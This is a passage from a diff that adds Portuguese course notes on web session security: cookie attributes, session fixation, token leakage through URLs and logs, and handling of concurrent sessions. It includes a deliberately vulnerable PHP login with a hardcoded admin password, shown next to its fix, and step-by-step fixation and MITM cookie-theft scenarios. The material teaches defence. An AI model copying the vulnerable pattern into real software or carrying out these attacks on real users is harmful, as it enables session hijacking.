+se vier com <code>Secure</code>, <strong>sem</strong> atributo <code>Domain</code> e com
+<code>Path=/</code>. Isso o torna host-only por construção — um subdomínio não pode mais setar
+um cookie com esse nome que afete o domínio pai. É o mitigação padrão-ouro atual contra
+"cookie tossing" entre subdomínios, e não está nos slides da disciplina porque é mais recente
+que a RFC. Ver OWASP Session Management Cheat Sheet, seção "Cookie Prefixes".
+</div>
+
+<h3>2.1 Domain na prática: a demo do vumbank.store</h3>
+
+<div class="calc-problem">
+<div class="prompt">📋 Demo ao vivo — Domain, host-only e o limite do Public Suffix (vumbank.store)</div>
+<div class="model-answer">
+<p class="origem">De onde vêm os valores: <code>vumbank.store</code> é o domínio de laboratório
+da disciplina; <code>admin.vumbank.store</code> foi resolvido manualmente via
+<code>/etc/hosts</code> — não existe registro DNS público para esse subdomínio, é só um
+"jeitinho" local para a demo funcionar ao vivo.</p>
+<ol class="steps">
+<li><strong>Sem <code>Domain</code>.</strong> Login em <code>vumbank.store</code> retorna
+<code>Set-Cookie: cook-sem-domain=valor-cook-sem-domain</code>, sem atributo <code>Domain</code>.
+O browser trata isso como <em>host-only</em>: o cookie é gravado com <code>domain=vumbank.store</code>
+implícito. Ao navegar para <code>admin.vumbank.store</code>, esse cookie <strong>não</strong> é
+enviado — o browser nega por padrão, presumindo que subdomínios não estão contemplados quando o
+servidor não disse nada.</li>
+<li><strong>Com <code>Domain=vumbank.store</code>.</strong> Um segundo cookie,
+<code>cook-com-domain</code>, é emitido com <code>Set-Cookie: cook-com-domain=valor-cook-com-domain;
+Domain=vumbank.store</code>. Ao acessar <code>admin.vumbank.store</code>, os dois cookies se
+comportam de forma diferente: o <code>cook-sem-domain</code> continua restrito ao host exato
+(não é enviado), mas o <code>cook-com-domain</code> é enviado normalmente — o servidor sinalizou
+explicitamente "quero que isso valha também para os meus subdomínios", e o browser respeita.</li>
+<li><strong><code>Domain=google.com</code> a partir de <code>vumbank.store</code>?</strong>
+Testado ao vivo e rejeitado pelo próprio browser, com o erro <code>Cookie has Domain Set to a
+Public Suffix</code> — um servidor não pode reivindicar domínio de uma origem que não é a sua.
+Essa validação é feita no lado do <em>cliente</em> (o browser recusa o <code>Set-Cookie</code>
+inteiro), não é uma cortesia do servidor de <code>google.com</code>.</li>
+</ol>
+<p>O que essa demo prova, na prática: <code>Domain=vumbank.store</code> é exatamente o
+mecanismo que um <strong>subdomínio menos confiável</strong> (linha <code>Domain</code> da
+tabela acima, exemplo <code>blog.theffz.net</code>) pode abusar para "empurrar" um cookie que
+substitui o da aplicação principal — é o pré-requisito técnico do ataque de session fixation via
+subdomínio da seção 3.</p>
+</div>
+</div>
+
+<p><strong>Path é independente de Domain.</strong> Um cookie com
+<code>Path=/lab05-atributos-dos-cookies/</code> é enviado em qualquer requisição cujo caminho
+comece por esse prefixo — mesmo que a página de destino não exista no backend, o browser envia
+o cookie baseado só na correspondência textual do caminho. Fora desse prefixo, o cookie "não
+existe" naquele contexto. Curiosidade testada em aula: o que acontece se o <code>Path</code>
+contiver um <code>../</code> (subindo um nível a partir do caminho atual)? O browser processa a
+navegação normalmente e aceita o cookie — ele resolve <code>../</code> como resolveria em
+qualquer caminho de URL, sem tratamento especial de segurança para esse atributo. O aviso da
+RFC 6265 §4.1.2.4 ("Path não pode ser usado para isolamento de segurança") não é teórico: um
+subdomínio compartilhado por múltiplas aplicações no mesmo host pode setar <code>Path=/</code>
+e "pisar" no escopo de outra.</p>
+
+<div class="callout">
+<strong>Pré-requisito conceitual: Same-Origin Policy (SOP).</strong> <code>Domain</code> só faz
+sentido porque o browser já implementa uma política mais ampla chamada <strong>Same-Origin
+Policy</strong>: <em>origem</em> é a tripla protocolo + host + porta, e o browser usa essa
+tripla para decidir o que um script pode ler (resposta de outra origem, DOM de outro frame) e o
+que o próprio browser anexa automaticamente a uma requisição (como o cookie). Mudou qualquer um
+dos três componentes, é outra origem. <code>Domain</code> no cookie afina esse comportamento só
+para o componente "host" (permitindo compartilhar entre subdomínios); não afeta protocolo nem
+porta. A relação entre SOP e <strong>CORS</strong> — o mecanismo que flexibiliza SOP para
+permitir que scripts de uma origem tratem respostas de outra, com raízes históricas no
+<code>crossdomain.xml</code> da era Flash — é tratada a fundo na Aula 0011; aqui, o que importa
+reter é só que <code>Domain</code> rege o envio automático do cookie pelo browser, não a
+permissão de um script <em>ler</em> a resposta de outra origem, que é uma decisão separada
+(cabeçalhos <code>Access-Control-Allow-*</code>).
+</div>
+
+<h2 id="session-fixation">3. Session Fixation: o ID não muda quando deveria</h2>
+
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> No código, o sinal é
+literalmente uma linha <em>ausente</em>: o handler de login chama <code>session_start()</code>
+(ou equivalente) mas nunca troca o identificador de sessão depois de validar a senha. Em teste
+dinâmico, o sinal é: capture o cookie de sessão <strong>antes</strong> de logar, faça login, e
+compare — se o valor não mudou, a aplicação está vulnerável a fixation.</div>
+
+<div class="pegadinha">
+<strong>Pegadinha de nomenclatura.</strong> O nome "session fixation" engana quem não conhece o
+ataque: soa como se o problema fosse uma sessão "presa"/travada, ou como se o atacante estivesse
+<em>fixando-se</em> na sessão de outra pessoa (o que soa mais parecido com hijacking). O nome na
+verdade descreve o que o <strong>atacante</strong> faz: ele <em>fixa</em> — planta, define
+antecipadamente — um valor de sessão conhecido, antes de a vítima autenticar. O bug real não é
+"roubar" nada; é a aplicação aceitar um ID de sessão que já existia antes do login e simplesmente
+promovê-lo para autenticado sem trocá-lo. Ver o quiz abaixo para a distinção formal com hijacking.
+</div>
+
+<p>Compare o código do <code>lab03</code> com o do <code>lab05</code> — é a mesma aplicação,
+uma linha de diferença:</p>
+
+<pre><code>// lab03 (vulnerável) — verifica-login.php
+if ($login == 'admin' && $senha == 'secreta123') {
+    session_start();
+    $_SESSION['esta-autenticado'] = "sim";
+    // o PHPSESSID gerado ANTES do login (na página de formulário) continua sendo o mesmo
+
+// lab05 (corrigido) — verifica-login.php
+if ($login == 'admin' && $senha == 'secreta123') {
+    session_start();
+    session_regenerate_id();   // <- a linha que fecha a fixation
+    $_SESSION['esta-autenticado'] = "sim";</code></pre>
+
+<p>O mecanismo, formalizado: se a aplicação emite um <code>PHPSESSID</code> assim que o usuário
+chega (mesmo anônimo, na tela de login) e <strong>nunca troca esse valor</strong> ao autenticar,
+um atacante pode explorar isso em quatro passos:</p>
+
+<ol class="steps">
+<li>Visitar a aplicação e capturar um <code>PHPSESSID</code> válido mas não-autenticado — este é
+o token que, a partir de agora, pertence ao <span class="circulo">atacante</span>.</li>
+<li>Induzir a vítima a usar esse <em>mesmo</em> ID <span class="circulo">atacante</span> — via
+link com o ID na URL, via <code>Domain</code> mal configurado (seção 2.1), ou simplesmente
+setando o cookie por XSS/MITM antes do login.</li>
+<li>Esperar a <span class="circulo">vítima</span> autenticar normalmente com login e senha dela
+— sem que ela saiba, é o mesmo <code>PHPSESSID</code> do passo 1 que está sendo promovido para
+"autenticado".</li>
+<li>Usar o mesmo <code>PHPSESSID</code> — que agora está autenticado como a <span class="circulo">vítima</span>,
+porque nunca foi trocado — sem que o atacante tenha visto a senha dela em nenhum momento.</li>
+</ol>
+<p>A correção é sempre a mesma: <strong>regenerar o identificador de sessão em toda transição de
+nível de privilégio</strong> — não só no login, mas também em qualquer elevação de privilégio
+dentro da mesma sessão.</p>
+
+<details class="quiz">
+<summary>Quiz — Session fixation e session hijacking são o mesmo ataque?</summary>
+<div class="answer">Não, e a diferença importa para a defesa. Em <strong>hijacking</strong>,
+o atacante <em>rouba</em> um token que já pertence à vítima autenticada (via XSS, sniffing,
+log). Em <strong>fixation</strong>, o atacante <em>planta</em> um token que ele já conhece
+<em>antes</em> da vítima autenticar, e espera a aplicação "promover" esse token para
+autenticado sem trocá-lo. A defesa contra hijacking é proteger o valor do token em trânsito e
+em repouso (HttpOnly, Secure, TLS); a defesa contra fixation é nunca confiar num ID de sessão
+que já existia antes da autenticação — sempre regenerar.</div>
+</details>
+
+<h2 id="secure">4. Secure: por que "meu app é 100% HTTPS" não basta</h2>
+
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> Olhe o <code>Set-Cookie</code>
+de um app "100% HTTPS": se não tem <code>Secure</code>, a pergunta certa não é "como o atacante
+chega no servidor via HTTP" (ele não precisa) — é "existe algum caminho, em qualquer página ou
+recurso não relacionado, onde o browser da vítima poderia emitir <em>uma única</em> requisição
+HTTP para este mesmo host?" Se a resposta for sim, o cookie está exposto.</div>
+
+<p>A flag <code>Secure</code> diz ao browser: "só mande este cookie em requisições HTTPS." A
+pergunta natural em aula: se o servidor só fala HTTPS (nem tem a porta 80 aberta), esse
+atributo ainda serve pra alguma coisa? A resposta é categórica: <strong>sim, e ignorar isso é
+um erro comum</strong>. A objeção "mas como ele vai mandar a requisição em HTTP se a porta 80
+nem está aberta no servidor?" parte de uma premissa errada: <strong>o atacante não precisa
+chegar no servidor real</strong>. Num cenário de MITM (rede local comprometida via ARP/DNS
+spoofing — mecanismo detalhado na Aula 0005), o adversário se posiciona <em>entre</em> a vítima
+e o servidor. Quando o browser da vítima tenta abrir uma conexão TCP na porta 80 para o host, é
+o atacante — não o servidor real — quem responde "sou eu, fala comigo". Como HTTP não exige
+certificado nenhum, ele consegue se passar pelo servidor sem qualquer prova de identidade; a
+porta 80 do servidor de verdade nunca chega a ser tocada, porque a conexão nem sai da rede
+local.</p>
+
+<h3>4.1 O cenário de ameaça completo</h3>
+<ol class="steps">
+<li>A vítima navega majoritariamente em HTTPS em <code>vumbank.store</code>, autenticada, com um
+cookie de sessão sem <code>Secure</code>. O MITM vê o tráfego HTTPS passar, mas não consegue ler
+o conteúdo (está cifrado).</li>
+<li>Em algum momento, a vítima acessa <em>outro</em> site qualquer em HTTP puro — isso é tudo que
+o atacante precisa: já posicionado nesse tráfego, ele pode <strong>alterar a resposta HTTP em
+trânsito</strong> e injetar, por exemplo, uma tag
+<code>&lt;img src="http://vumbank.store/qualquercoisa.jpg"&gt;</code>.</li>
+<li>O browser da vítima, ao renderizar essa página, dispara automaticamente uma requisição HTTP
+(não HTTPS) para <code>vumbank.store</code> buscando essa imagem — e, como o cookie de sessão
+<strong>não</strong> tem <code>Secure</code>, o browser o anexa a essa requisição HTTP em texto
+claro.</li>
+<li>O atacante, já no meio do caminho, captura o cookie ali. Sequestro completo de sessão, sem
+nunca ter quebrado TLS.</li>
+</ol>
+<p>Um detalhe técnico levantado em aula: essa requisição HTTP para buscar a imagem é,
+tecnicamente, uma origem diferente da conexão HTTPS (origem inclui o protocolo) — mas isso não
+impede o envio do cookie, porque <code>SameSite</code> não bloqueia mudança de protocolo dentro
+do "mesmo site", e nada além do atributo <code>Secure</code> existe para impedir que um cookie
+trafegue em HTTP para o mesmo host.</p>
+
+<div class="callout warn">
+<strong>Por que "eu não tenho a porta 80 aberta" não é uma defesa.</strong> Não existe um "túnel
+mágico" onde o dado desaparece no browser da vítima e reaparece só no servidor de destino. Toda
+comunicação passa por uma sequência de saltos de rede antes de chegar ao servidor real, e
+qualquer um desses saltos — o roteador Wi-Fi comprometido, o provedor, um atacante fazendo ARP
+spoofing na LAN — pode interceptar a tentativa de conexão HTTP <em>antes</em> dela sair da rede
+local, sem que o servidor real jamais saiba que essa requisição existiu. A ausência da porta 80
+no servidor real é irrelevante para esse ataque específico; ela só impediria um cliente de falar
+HTTP <em>diretamente</em> com o servidor de verdade — não impede um atacante on-path de fingir
+ser o servidor.
+</div>
+
+<h2 id="httponly">5. HttpOnly: acesso client-side, não HTTP vs. HTTPS</h2>
+
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> Toda vez que a pergunta
+falar em "acesso via JavaScript/DOM" ou "<code>document.cookie</code>", a resposta é
+<code>HttpOnly</code>. Toda vez que falar em "canal de transporte"/"HTTP vs. HTTPS", a resposta é
+<code>Secure</code>. Os dois nomes competem pela mesma palavra ("Http") mas protegem eixos
+completamente diferentes — ver a pegadinha abaixo.</div>
+
+<p>O atributo <code>HttpOnly</code> instrui o browser a <strong>não expor esse cookie a
+mecanismos client-side</strong> — na prática, principalmente JavaScript, mas o princípio vale
+para qualquer tecnologia do lado do cliente (CSS, WebAssembly, e historicamente Flash/Silverlight).
+O nome é traiçoeiro: apesar do "Http" no nome, <strong>HttpOnly não tem nada a ver com o
+protocolo ser HTTP ou HTTPS</strong> — essa distinção é inteiramente do atributo
+<code>Secure</code>.</p>
+
+<div class="pegadinha">
+<strong>Pegadinha — o erro que 10 a 20% da turma comete.</strong> O professor avisa a turma
+diretamente: "vocês vão errar isso na prova, entre 10 e 20% da turma erra, porque os nomes
+enganam" — se ele descrever o comportamento do <code>Secure</code> e perguntar "isso é
+<code>HttpOnly</code>?", a resposta certa é "falso" (e vice-versa). São dois eixos ortogonais:
+<code>Secure</code> = "por qual canal de transporte este cookie pode trafegar";
+<code>HttpOnly</code> = "quem no lado do cliente pode ler o valor deste cookie". Um cookie pode
+ter as duas flags, nenhuma, ou só uma.
+</div>
+
+<h3>5.1 Demonstração exata</h3>
+<p>Login gera dois cookies: um marcado <code>HttpOnly</code> (<code>meu_cook_httponly</code>) e
+outro sem nenhuma flag. Uma página com um botão chama <code>alert(document.cookie)</code>. Ao
+clicar: a string retornada mostra <strong>apenas</strong> o cookie sem <code>HttpOnly</code> —
+o cookie protegido não aparece no valor, como se nunca tivesse existido; não há erro, o browser
+simplesmente omite esse cookie específico da string retornada por <code>document.cookie</code>.
+<code>document</code> é a interface que o JavaScript do browser tem para o DOM (Document Object
+Model) da página carregada; <code>document.cookie</code> é só um dos muitos atributos que esse
+objeto expõe (junto com a URL, o HTML renderizado etc.) — <code>HttpOnly</code> filtra
+especificamente esse atributo.</p>
+
+<h3>5.2 O ataque que HttpOnly fecha</h3>
+<p><code>HttpOnly</code> é uma camada de defesa especificamente contra <strong>XSS</strong>
+(Aulas 0009–0010): se um atacante conseguir injetar JavaScript na página (refletido, persistido
+ou DOM-based), esse script normalmente conseguiria roubar o cookie de sessão simplesmente lendo
+<code>document.cookie</code> e mandando para um servidor externo. Com <code>HttpOnly</code>,
+mesmo um XSS bem-sucedido não consegue ler esse valor especificamente — não elimina o XSS, mas
+neutraliza esse vetor de exfiltração específico.</p>
+
+<details class="quiz">
+<summary>Quiz — nomenclatura Secure vs. HttpOnly (o erro que 10–20% da turma comete)</summary>
+<div class="answer">
+"Um cookie marcado como <code>HttpOnly</code> não é enviado em requisições HTTP sem TLS." —
+Verdadeiro ou falso? <strong>Falso.</strong> Essa é a descrição do atributo <code>Secure</code>,
+não do <code>HttpOnly</code>. Um cookie <code>HttpOnly</code> (sem <code>Secure</code>) é
+enviado normalmente tanto em HTTP quanto em HTTPS — o que ele impede é o <em>acesso via
+JavaScript/DOM</em> (<code>document.cookie</code>), independente do protocolo de transporte
+usado na requisição. São dois eixos ortogonais: <code>Secure</code> = "por qual canal de
+transporte este cookie pode trafegar"; <code>HttpOnly</code> = "quem no lado do cliente pode
+ler o valor deste cookie". Um cookie pode ter as duas flags, nenhuma, ou só uma.
+</div>
+</details>
+
+<h2 id="boas-praticas-token">6. Boas práticas adicionais sobre manipulação de token</h2>
+
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> O sinal comum às três
+subseções abaixo: o token de sessão aparece em <strong>qualquer lugar que não seja o valor de um
+cookie <code>HttpOnly</code></strong> — na querystring, no header <code>Referer</code> de um
+próximo pulo, ou embutido no HTML/JS da página. Sempre que isso acontece, toda a proteção de
+<code>HttpOnly</code> foi contornada por um caminho que ela nunca cobria.</div>
+
+<h3>6.1 Nunca coloque o token na URL</h3>
+<p>Colocar o valor do cookie/token de sessão na URL (querystring) traz três problemas
+simultâneos: (1) fica gravado no <strong>histórico do navegador</strong>; (2) fica gravado em
+<strong>logs de servidor e de proxies</strong> intermediários, que costumam registrar a URL
+completa de cada requisição; (3) — o mais sutil — <strong>anula completamente a proteção de
+<code>HttpOnly</code></strong>. <code>HttpOnly</code> só protege o atributo
+<code>document.cookie</code>; a URL da página atual é acessível via
+<code>document.location</code>/<code>document.URL</code>, que não são protegidos por essa flag.
+Um script malicioso (XSS) que não conseguiria ler o cookie via <code>document.cookie</code>
+consegue ler o mesmo token de volta se ele estiver na URL — todo o trabalho de marcar o cookie
+como <code>HttpOnly</code> foi desperdiçado.</p>
+
+<h3>6.2 Vazamento via cabeçalho Referer</h3>
+<p>Se o token está numa URL e o usuário navega dessa página para outro destino (inclusive
+cross-site), o cabeçalho <code>Referer</code> da requisição seguinte pode carregar a URL de
+origem completa — token incluso — direto para o destino, que nem precisa fazer nada de especial
+para recebê-lo. Browsers modernos mitigam isso com políticas de <code>Referrer-Policy</code>
+mais restritivas por padrão, mas não é uma garantia universal, especialmente em aplicações mais
+antigas ou mal configuradas — mais uma razão para nunca colocar o token na URL.</p>
+
+<h3>6.3 Não coloque o token no corpo do HTML por engano</h3>
+<p>A mesma lógica da seção 6.1 vale para qualquer lugar do documento acessível via DOM: se você
+não usa cookie e decide, por exemplo, embutir o token diretamente no HTML (num campo hidden, num
+atributo <code>data-*</code>, numa variável JavaScript global) achando que "não é cookie, então
+<code>HttpOnly</code> não se aplica mesmo assim" — o raciocínio está certo, mas na direção
+errada: <code>HttpOnly</code> nunca protegeu esse valor, porque essa proteção é exclusiva do
+mecanismo de cookie. Qualquer token acessível via DOM tem exatamente o mesmo risco de
+exfiltração via XSS que um cookie sem <code>HttpOnly</code> teria.</p>
+
+<h2 id="logs">7. Tokens e credenciais em logs de aplicação</h2>
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> Pergunte "quem, além do
+usuário e da aplicação, consegue ver este valor?" — se a resposta inclui um time de suporte, um
+SOC terceirizado, ou qualquer app instalado no mesmo celular, o token de sessão vazou de um canal
+que ninguém pensa em proteger porque "é só log".</div>
+<p>Cuidado com o que entra nos seus logs — em especial ao usar alguma forma de logging
+"aspect-oriented" (interceptar e logar automaticamente toda requisição/transação) sem filtrar o
+que está sendo registrado. Se o log de cada transação inclui o token de sessão do usuário "pra
+rastreabilidade", qualquer pessoa com acesso a esse log tem, na prática, acesso à sessão de
+qualquer usuário registrado ali — inclusive quem só deveria ver "está dando erro ou não está".</p>
+<ul>
+<li><strong>Server-side.</strong> Times de suporte (help desk) ou SOC terceirizados
+frequentemente têm acesso a dashboards de log agregado para diagnosticar problemas de
+aplicação. Se o token de sessão aparece nesses logs, esse time — que não deveria ter nenhum
+poder de autenticação sobre a aplicação — passa a poder sequestrar a sessão de qualquer usuário
+só abrindo o dashboard.</li>
+<li><strong>Client-side (mobile é pior).</strong> Em aplicativos móveis, além do log do
+servidor, existe também o log gerado localmente no dispositivo — e é comum (por descuido, não
+por design) escrever esse log num local de armazenamento compartilhado, acessível a outros
+aplicativos instalados no mesmo dispositivo, em vez de mantê-lo isolado na sandbox do próprio
+app. Um aplicativo malicioso instalado no mesmo aparelho (um "joguinho" qualquer) pode
+simplesmente varrer esse armazenamento comum procurando padrões de log de aplicações mal
+implementadas — login, senha e token de sessão em texto claro — e sequestrar a conta sem
+qualquer interação da vítima além de ter instalado o app malicioso.</li>
+</ul>
+
+<h2 id="multiplas-sessoes">8. Gerenciamento de múltiplas sessões simultâneas</h2>
+
+<div class="reconhecer">
+<strong>Pra que serve saber isso / como reconhecer no problema.</strong> Esta seção não é sobre um
+bug único — é sobre uma decisão de design que toda aplicação com múltiplos dispositivos precisa
+tomar explicitamente. Reconheça o problema perguntando: "o que esta aplicação faz quando o mesmo
+usuário loga de dois lugares ao mesmo tempo?" Se a resposta é "nunca pensamos nisso", a aplicação
+provavelmente caiu por acidente na opção 2 (abaixo) sem nenhuma das proteções que a tornam segura
+(sessões identificáveis, revogação seletiva).</div>
+
+<p>Cenário: um usuário acessa a aplicação pelo navegador A e, em paralelo, pelo navegador B (ou
+celular). Como a aplicação deveria tratar isso? Há três opções concretas, cada uma com uma
+consequência de segurança/UX diferente:</p>
+
+<ol class="steps">
+<li><strong>Opção 1 — um único token compartilhado entre logins.</strong> O backend gera uma
+sessão no primeiro login e, em qualquer login subsequente do mesmo usuário, devolve o
+<em>mesmo</em> token já existente em vez de gerar um novo. Problema: a aplicação perde qualquer
+capacidade de diferenciar de onde vem cada acesso — não dá para saber, sem inferência por
+IP/user-agent, se o segundo acesso é o dono legítimo no celular ou um adversário que capturou o
+token; e se o token vaza uma única vez, <strong>todos</strong> os "dispositivos" caem juntos,
+porque tecnicamente é a mesma sessão. Ninguém implementa isso — é ruim demais.</li>
+<li><strong>Opção 2 — múltiplos tokens simultâneos (o padrão atual).</strong> Cada novo login
+gera um token de sessão diferente, independente dos outros já ativos. É o comportamento mais
+comum hoje: dá para estar logado no navegador do trabalho, no celular e no tablet ao mesmo
+tempo, cada um com seu próprio token — revogar um não afeta os outros.</li>
+<li><strong>Opção 3 — novo login revoga a sessão anterior.</strong> Cada novo login mata
+explicitamente qualquer sessão anterior do mesmo usuário. Problema de UX óbvio: usar dois
+dispositivos ao mesmo tempo vira impraticável — o segundo login sempre derruba o primeiro.</li>
+</ol>
+
+<h3>8.1 Contexto histórico: por que a opção 3 caiu de moda</h3>
+<p>Por volta de 2010–2011, a literatura e a indústria discutiam "sessões concorrentes"
+recomendando algo próximo da opção 3 — permitir só uma sessão ativa por vez reduz a superfície
+de ataque, então era tratado como boa prática de segurança "por padrão". O problema é que, no
+mesmo período, a popularização dos smartphones tornou normal ter, simultaneamente, um laptop e
+um celular logados na mesma conta — ficar sendo deslogado de um dispositivo toda vez que se
+logava em outro se tornou uma fricção de UX inaceitável para o usuário comum. A indústria migrou,
+de forma geral, para tratar a opção 2 (múltiplas sessões simultâneas) como aceitável — mas isso
+não é uma regra absoluta; depende do modelo de negócio da aplicação.</p>
+
+<h3>8.2 O exemplo da Netflix (e por que ele não é só sobre segurança)</h3>
+<p>A Netflix — e outras plataformas de streaming (Disney+ etc.) — não pode permitir sessões
+simultâneas irrestritas: se uma única assinatura pudesse ser logada e usada por um número
+arbitrário de dispositivos ao mesmo tempo, o modelo de negócio de assinatura por família
+simplesmente quebraria (o exemplo dado em aula, de forma bem-humorada, é uma conta compartilhada
+entre múltiplas famílias/parceiros ao mesmo tempo). Por isso a Netflix impõe um <strong>limite
+de sessões/telas simultâneas por plano</strong> (o número varia — 2, 3, 4, 5 — conforme o plano
+contratado) e também aplica restrições geográficas. Além disso, dá ao usuário uma interface para
+gerenciar essas sessões. A motivação é dupla, e as duas metades importam para esta disciplina:</p>
+<ul>
+<li><strong>Modelo de negócio</strong> — impedir compartilhamento de conta além do que o plano
+permite.</li>
+<li><strong>Segurança</strong> — a mesma infraestrutura de "sessões identificáveis com limite" é
+o que viabiliza uma <strong>interface de gerenciamento de sessões</strong>: o usuário pode ver
+quais dispositivos estão logados e revogar qualquer um individualmente, sem precisar trocar a
+senha da conta inteira. Se um dispositivo for sequestrado (token roubado, app malicioso), o
+usuário mata só aquela sessão específica.</li>
+</ul>
+<p>Importante notar que <strong>o limite de sessões simultâneas é controle de acesso aplicado
+por cima da autenticação, não é controle de sessão em si</strong> — dá para ter N sessões
+autenticadas válidas e ainda assim ter o streaming negado numa delas (a N+1ª tela) porque o
+plano permite menos telas do que sessões ativas; é a mesma separação autenticação-vs-autorização
+que a Aula 0008 formaliza para IDOR e escalação de privilégio.</p>
+
+<h3>8.3 Sessão única por motivo comercial: eventos ao vivo</h3>
+<p>Outro exemplo citado em aula: transmissões pagas de eventos ao vivo únicos (o professor usa
+"Mr. Olympia" como exemplo) costumam permitir <strong>apenas uma sessão assistindo por vez</strong>
+por credencial — diferente do modelo de assinatura mensal da Netflix, aqui o valor do produto é
+tão concentrado num evento específico (dezenas de dólares por um evento de poucas horas) que a
+plataforma não tolera nenhum compartilhamento simultâneo, nem dentro do limite "família" que
+outras plataformas aceitam.</p>
+
+<h3>8.4 Implementação técnica: sessões identificáveis e revogação seletiva</h3>
+<p>O modelo que viabiliza tudo isso (Netflix, Google e afins) combina algumas peças:</p>
+<ol class="steps">
+<li><strong>Sessões identificáveis, não anônimas.</strong> Cada token de sessão é associado a
+metadados do dispositivo (User-Agent, IP, geolocalização) e persistido (Redis/DynamoDB), não
+"gerado e esquecido" — isso é o que viabiliza a tela de "dispositivos conectados".</li>
+<li><strong>Access token de vida curta + refresh token de vida longa.</strong> O access token
+(minutos) é o que efetivamente autoriza requisições; se vazar, o dano é limitado no tempo. O
+refresh token (dias/meses, guardado com <code>HttpOnly</code>) só serve para emitir novos
+access tokens — e pode ser revogado individualmente por dispositivo sem afetar os outros.</li>
+<li><strong>Revogação seletiva.</strong> "Sair desta TV" invalida só o refresh token daquele
+dispositivo no banco — o celular continua logado. Isso só é possível porque as sessões são
+identificáveis; um esquema de token opaco sem estado no servidor não permite revogação granular
+nenhuma.</li>
+<li><strong>Step-up authentication e análise comportamental.</strong> Ações sensíveis (mudar
+senha, mudar plano) exigem re-autenticação mesmo com sessão válida; "impossible travel" (login
+no Brasil e requisição na Rússia 10 min depois) invalida preventivamente todos os tokens do
+usuário — uma resposta automática a um sinal de hijacking, sem esperar o usuário reportar.</li>
+</ol>
+
+<div class="callout win">
+<strong>O ponto transversal que atravessa as três opções.</strong> Independente de qual política
+de sessões concorrentes uma aplicação escolhe (2 ou 3, raramente 1), <strong>dar ao usuário uma
+interface própria de visualização e revogação de sessões é sempre boa prática</strong> — ela
+transforma "fui hackeado, preciso trocar a senha de tudo e torcer" em "vi um dispositivo
+estranho na lista, revoguei só aquela sessão, problema resolvido sem fricção". A Netflix combina
+isso com reautenticação para ações sensíveis — o mesmo padrão de step-up authentication.
+</div>
+
+<div class="ask-teacher">
+Perguntar ao professor: os slides levantam a pergunta sobre sessões concorrentes mas não dão
+uma resposta fechada — vale confirmar se a disciplina espera que a gente cite o modelo
+access/refresh token (OAuth2/OIDC) como resposta "correta" na prova, ou se a resposta esperada
+é mais simples (ex.: "depende da regra de negócio, mas dar uma interface de revogação de
+sessões é sempre uma boa prática, independente da política escolhida").
+</div>
+
+<h2>Fonte primária recomendada</h2>
+<p class="source">
+<a href="https://www.rfc-editor.org/rfc/rfc6265">RFC 6265 — HTTP State Management Mechanism</a>,
+em especial a Seção 8 (Security Considerations) — é a única fonte que formaliza "ambient
+authority", a fraqueza de integridade do atributo Secure (§8.6) e as regras exatas de
+domain-matching que explicam o ataque de <code>Domain</code> desta aula. Nota de fonte: o
+arquivo local <code>RFC/6262 - HTTP State Management Mechanism.md</code> está rotulado como
+RFC 6262 mas o conteúdo é integralmente da RFC 6265 (Barth, abril de 2011) — vale confirmar
+com o professor qual RFC a disciplina realmente cobra, já que RFC 6262 (sobre draft de HTTP
+State Management de 1999) não é o documento salvo. Complementar:
+<a href="https://cheatsheetseries.owasp.org/cheatsheets/Session_Management_Cheat_Sheet.html">OWASP Session Management Cheat Sheet</a>
+para os prefixos <code>__Host-</code>/<code>__Secure-</code>, recomendações de timeout/renovação
+e o guia dedicado de <a href="https://cheatsheetseries.owasp.org/cheatsheets/Cryptographic_Storage_Cheat_Sheet.html">geração
+de valores aleatórios/CSPRNG</a> para qualquer token (sessão, reset de senha, CSRF, confirmação
+de e-mail). Para os estudos de caso históricos da seção 1: a pesquisa de Samy Kamkar sobre a
+previsibilidade do gerador de sessão do PHP (2010) e a quebra pública da cifra Crypto1 do
+MIFARE Classic por pesquisadores da Radboud University (~2008–2009) são os dois casos citados
+em aula — vale procurar os papers originais se for aprofundar além do que está registrado aqui.
+</p>
+
+<div class="callout">
+<strong>Nota de reconciliação — slide 2026.2.</strong> O arquivo
+<code>Slides 2026.2/0x03-session-management-full.pdf</code> tem hash MD5 diferente da versão
+usada originalmente para montar esta lição (<code>AV1/Aulas/0x03-session-management-full.pdf</code>),
+mas a comparação do texto extraído das 195 páginas de ambas as versões (via <code>pypdf</code>)
+não encontrou <strong>nenhuma</strong> diferença textual — mesmo conteúdo, slide a slide. A
+única diferença encontrada foi de metadata (novo export gerado em 2026-09-11 via Quartz/macOS,
+em vez do <code>pdf-lib</code> usado no export de março) e um ícone decorativo pequeno
+(<code>Im2.png</code>, 271×241) removido do slide de título — sem nenhum impacto de conteúdo.
+Conclusão: nada precisou ser adicionado ou corrigido nesta lição por causa da atualização do
+slide; o conteúdo já registrado aqui (geração de token, atributos de cookie, session fixation,
+múltiplas sessões) continua fiel à versão vigente em 2026.2.
+</div>
+
+<div class="nav">
+<a href="0007-hsts-e-hardening-https.html">&larr; HSTS e hardening de HTTPS</a>
+<a href="0009-falhas-mecanismo-autenticacao.html">Falhas no mecanismo de autenticação &rarr;</a>
+</div>
+
+</div>
+</div>
+</body>
+</html>
